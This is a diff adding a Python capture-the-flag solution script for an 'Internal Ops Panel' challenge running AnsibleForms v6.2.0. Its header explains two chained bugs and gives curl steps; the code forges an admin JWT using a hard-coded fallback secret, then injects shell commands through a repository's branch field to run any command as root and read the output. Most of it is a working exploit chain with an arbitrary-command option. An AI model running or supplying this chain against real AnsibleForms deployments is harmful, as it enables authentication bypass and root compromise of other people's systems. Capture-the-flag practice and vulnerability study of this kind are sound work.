@@ -1,0 +1,187 @@
+#!/usr/bin/env python3
+r'''
+===========================================================================
+ BYPASS CTF  -  Internal Ops Panel
+===========================================================================
+ Points : 250
+ Author : devjr
+ URL    : http://52.64.166.37:20143/   (instance is ephemeral + per-team)
+ Flag   : BYPASS{a467b86e5e3d1704f2da33c8cf45f2ef}
+          (random per deployment - re-run this file against YOUR live
+           instance to pull the flag it was seeded with)
+
+ Prompt : "A small internal tool some ops teams use to trigger automated
+           jobs from a web form... Find out what it trusts that it really
+           shouldn't."
+
+---------------------------------------------------------------------------
+ TL;DR  -  what it "trusts that it shouldn't"
+---------------------------------------------------------------------------
+ The app is AnsibleForms v6.2.0. Two chained bugs:
+
+ (1) AUTH BYPASS  (CVE-2026-73969)
+     It signs/verifies JWTs with a secret from $ACCESS_TOKEN_SECRET, but
+     when that env var is unset it falls back to a HARD-CODED public value
+     baked into the source:
+
+         server/config/auth.config.js
+         secret: process.env.ACCESS_TOKEN_SECRET || "j6fz%Q9S2YJC?x|u"
+
+     The JWT verifier (server/src/auth/auth_jwt.js) only checks that the
+     payload has a truthy `access` field - it never reloads the user from
+     the DB, and the admin middleware simply trusts the roles/options
+     claimed INSIDE the token:
+
+         server/src/lib/middleware.js
+         if(!req.user.user.roles.includes("admin")) ...deny
+
+     So anyone who knows the fallback secret can mint a token that claims
+     roles:["admin"] and becomes a full admin. That is the thing it
+     "trusts that it really shouldn't": a self-signed role claim.
+
+ (2) COMMAND INJECTION -> RCE  (CVE-2026-73968)
+     As admin you can manage "repositories". The repo clone job builds a
+     shell command by string-concatenating the user-controlled `branch`
+     field, unsanitised:
+
+         git clone -b <branch> --verbose <uri> <name>
+
+     Setting branch = `main;<your command> #` breaks out of the clone and
+     runs <your command>. The job's captured stdout/stderr is returned in
+     the repository record's `output` field. The process runs as root.
+
+ Flag lives at /root/flag.txt. We forge an admin token, create a repo with
+ an injected branch that runs `cat /root/flag.txt`, trigger the clone, and
+ read the output back.
+
+---------------------------------------------------------------------------
+ MANUAL REPRO (curl), if you want to see each step by hand
+---------------------------------------------------------------------------
+ # 1. confirm version (unauthenticated)
+ curl -s http://HOST:PORT/api/v2/version        # -> {"version":"6.2.0",...}
+
+ # 2. forge token with secret "j6fz%Q9S2YJC?x|u", HS256, payload:
+ #    {"user":{"roles":["public","admin"],"options":{...}},"access":true,
+ #     "iat":..,"exp":..,"iss":"ansibleforms"}
+ #    (the forge_token() function below does exactly this)
+
+ # 3. create repo with the injected branch
+ curl -s -X POST http://HOST:PORT/api/v2/repository \
+      -H "Authorization: Bearer $TOKEN" -H 'Content-Type: application/json' \
+      -d '{"name":"pwn","uri":"https://example.invalid/x.git",
+           "branch":"main;cat /root/flag.txt #","description":"x",
+           "use_for_config":0,"use_for_forms":0,"use_for_playbooks":0,
+           "use_for_vars_files":0,"rebase_on_start":0}'
+
+ # 4. fire the clone job (command injection executes here)
+ curl -s -X POST http://HOST:PORT/api/v2/repository/pwn/clone/ \
+      -H "Authorization: Bearer $TOKEN"
+
+ # 5. read the output back -> contains the flag
+ curl -s http://HOST:PORT/api/v2/repository -H "Authorization: Bearer $TOKEN"
+
+---------------------------------------------------------------------------
+ RUN THIS FILE  (pure stdlib, no pip installs needed)
+---------------------------------------------------------------------------
+     py -3  Internal_Ops_Panel.txt                         # uses default URL
+     py -3  Internal_Ops_Panel.txt  http://HOST:PORT       # your instance
+     py -3  Internal_Ops_Panel.txt  http://HOST:PORT "id;uname -a"  # any cmd
+
+ It prints the forged token, the raw command output, and the parsed flag.
+===========================================================================
+'''
+import sys, re, json, time, hmac, hashlib, base64, urllib.request, urllib.error
+
+DEFAULT_URL = "http://52.64.166.37:20143"
+SECRET      = "j6fz%Q9S2YJC?x|u"   # hard-coded fallback JWT secret (v6.2.0)
+REPO        = "pwn"                 # repository name we create/reuse
+
+
+def _b64u(b):
+    return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+
+
+def forge_token(secret=SECRET):
+    """CVE-2026-73969: sign an HS256 admin JWT with the fallback secret."""
+    now = int(time.time())
+    user = {
+        "username": "administrator",
+        "type": "local",
+        "roles": ["public", "admin"],          # <- the claim it blindly trusts
+        "options": {
+            "allowLogin": True, "showSettings": True, "showDesigner": True,
+            "showLogs": True, "allowBackupOps": True, "allowScheduledJobs": True,
+            "allowStoredJobs": True, "showJobs": True,
+        },
+    }
+    payload = {"user": user, "access": True,
+               "iat": now, "exp": now + 7 * 24 * 3600, "iss": "ansibleforms"}
+    seg = (_b64u(json.dumps({"alg": "HS256", "typ": "JWT"}, separators=(",", ":")).encode())
+           + "." +
+           _b64u(json.dumps(payload, separators=(",", ":")).encode()))
+    sig = hmac.new(secret.encode(), seg.encode(), hashlib.sha256).digest()
+    return seg + "." + _b64u(sig)
+
+
+def _req(base, method, path, token, body=None):
+    data = json.dumps(body).encode() if body is not None else None
+    r = urllib.request.Request(base + path, data=data, method=method,
+                               headers={"Authorization": "Bearer " + token,
+                                        "Content-Type": "application/json"})
+    try:
+        with urllib.request.urlopen(r, timeout=30) as resp:
+            return resp.status, resp.read().decode(errors="replace")
+    except urllib.error.HTTPError as e:
+        return e.code, e.read().decode(errors="replace")
+
+
+def run_cmd(base, cmd):
+    """CVE-2026-73968: run `cmd` as root through the git-clone branch injection."""
+    token = forge_token()
+    branch = "main;" + cmd + " #"          # break out of git clone, comment the rest
+    repo = {"name": REPO, "uri": "https://example.invalid/x.git", "branch": branch,
+            "user": None, "password": "", "description": "x",
+            "use_for_config": 0, "use_for_forms": 0, "use_for_playbooks": 0,
+            "use_for_vars_files": 0, "rebase_on_start": 0, "cron": None}
+    _req(base, "POST", "/api/v2/repository", token, repo)          # create (may already exist)
+    _req(base, "PUT",  "/api/v2/repository/" + REPO, token, repo)  # ensure our branch payload
+    _req(base, "POST", "/api/v2/repository/%s/clone/" % REPO, token, {})  # trigger -> RCE
+    time.sleep(2)
+    _, out = _req(base, "GET", "/api/v2/repository", token)
+    try:
+        for rec in json.loads(out).get("records", []):
+            if rec.get("name") == REPO:
+                return token, rec.get("output", "")
+    except Exception:
+        pass
+    return token, out
+
+
+def main():
+    base = (sys.argv[1] if len(sys.argv) > 1 else DEFAULT_URL).rstrip("/")
+    cmd  = sys.argv[2] if len(sys.argv) > 2 else "cat /root/flag.txt"
+
+    # sanity: confirm it is the vulnerable version
+    try:
+        _, v = _req(base, "GET", "/api/v2/version", "x")
+        print("[*] target  :", base, "->", v.strip())
+    except Exception as e:
+        print("[!] could not reach target:", e); sys.exit(1)
+
+    token, out = run_cmd(base, cmd)
+    print("[*] forged admin JWT:\n   ", token)
+    print("[*] command : ", cmd)
+    print("[*] raw output:\n" + "-" * 60)
+    print(out)
+    print("-" * 60)
+
+    m = re.search(r"BYPASS[_A-Za-z]*\{[^}]*\}", out)
+    if m:
+        print("\n[+] FLAG:", m.group(0))
+    else:
+        print("\n[*] no flag pattern in output (command may not have been "
+              "`cat /root/flag.txt`, or instance changed).")
+
+
+if __name__ == "__main__":
+    main()
